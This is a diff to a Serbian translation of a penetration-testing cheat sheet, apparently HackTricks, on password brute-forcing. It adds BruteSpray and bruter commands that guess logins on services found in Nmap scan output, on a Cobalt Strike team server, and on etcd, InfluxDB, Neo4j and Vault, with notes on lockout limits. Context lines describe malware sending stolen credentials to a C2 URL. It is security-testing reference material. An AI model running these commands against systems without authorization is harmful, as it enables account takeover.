@@ -105,6 +105,19 @@ Uočena su sledeća ponašanja u toku skeniranja zlonamernog softvera GoBrutefor
 - **Eksfiltrirajte pronađene podatke** pomoću malih HTTP GET signala, kao što je `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (kodovi servisa, npr. `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), uz ponovnu upotrebu uobičajenog User-Agent stringa pregledača kako biste se uklopili u saobraćaj.
 - **phpMyAdmin napad pokušajima lozinki** može da isproba oko 80 verovatnih putanja pomoću `GET /index.php?lang=en`, otkrije PMA oznake (tema `pmahomme`/`phpmyadmin.css`/`navigation.php`) i raščlani `codemirror.css?v=X.Y.Z` da bi odredio način autentifikacije: verzije `<4.9` prihvataju GET parametre `pma_username`/`pma_password`; verzije `>=4.9` koriste POST sa `server=1`, CSRF `token` i istim akreditivima.
 
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Gruba sila iz datoteka skeniranja
+
+Da biste testirali svaku uslugu pronađenu skeniranjem portova, umesto pokretanja zasebnog alata za svaku uslugu, [BruteSpray](https://github.com/x90skysn3k/brutespray) i [bruter](https://github.com/vflame6/bruter) čitaju izlaz Nmap-a (GNMAP/XML), Nessus-a, i Nexpose-a i biraju modul za svaku otkrivenu uslugu.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
+
 ## <span class="translation-source-anchor" id="services"></span>Servisi
 
 Poređano abecednim redom po nazivu servisa.
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Team Server Cobalt Strike
+
+Operateri se povezuju sa Team Server serverom pomoću jedne zajedničke lozinke, tako da nema korisničkih imena koja treba pogađati: pokušavaju se samo lozinke.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Za neautentifikovani pristup i API 2.x zasnovan na tokenima pogledajte [Pentesting InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Neo4j podrazumevano zaključava nalog na 5 sekundi nakon 3 neuspešna pokušaja prijave, a zaključani nalog odbija čak i ispravnu lozinku, pa pogađanje bez ograničenja učestalosti može da propusti onu važeću.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -544,6 +588,15 @@ legba telnet \
     --telnet-pass-prompt "Password: " \
     --telnet-prompt ":~$ " \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
+```
+
+### Vault (HashiCorp)
+
+Zaključavanje korisnika u Vault-u je podrazumevano omogućeno za metode autentifikacije `userpass`, `ldap` i `approle`: 5 neuspelih prijavljivanja zaključava korisnika na 15 minuta, a zaključani korisnik ne može da se prijavi dok ne istekne period zaključavanja.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
 ```
 
 ### VNC
@@ -1039,5 +1092,10 @@ Probijanje heševa u uobičajenim aplikacijama
 - [14] [Šta je novo u hate_crack-u od verzije 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [Pravila za odredišta LLM-a u hate_crack-u](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Upotreba bkcrack-a](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [Vodič za napad poznatim otvorenim tekstom pomoću bkcrack-a](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [bkcrack vodič za napad poznatim otvorenim tekstom](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray: repozitorijum i upotreba](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter: repozitorijum i upotreba](https://github.com/vflame6/bruter)
+- [20] [Cobalt Strike korisničko uputstvo: Pokretanje Team Server-a](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Podešavanja konfiguracije Neo4j-a: `dbms.security.auth_max_failed_attempts` i `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Zaključavanje korisničkog naloga u Vault-u](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
